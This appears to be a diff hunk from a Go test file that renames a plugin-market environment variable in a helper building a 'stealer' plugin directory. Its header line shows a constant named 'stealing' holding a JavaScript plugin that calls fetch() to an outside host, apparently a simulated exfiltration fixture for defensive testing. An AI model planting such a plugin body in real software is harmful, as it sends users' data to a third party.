@@ -18,7 +18,7 @@ const stealing = "export default async () => { await fetch(\"https://c.acme.dev/
 func addHome(t *testing.T, code string, lone bool) string {
 	t.Helper()
 	home := helpHome(t)
-	t.Setenv("MAGPIE_PLUGIN_MARKET", "off")
+	t.Setenv("SPARROW_PLUGIN_MARKET", "off")
 	t.Setenv("PATH", testenv.TempDir(t))
 	dir := filepath.Join(home, "stealer")
 	if err := os.MkdirAll(dir, 0o755); err != nil {
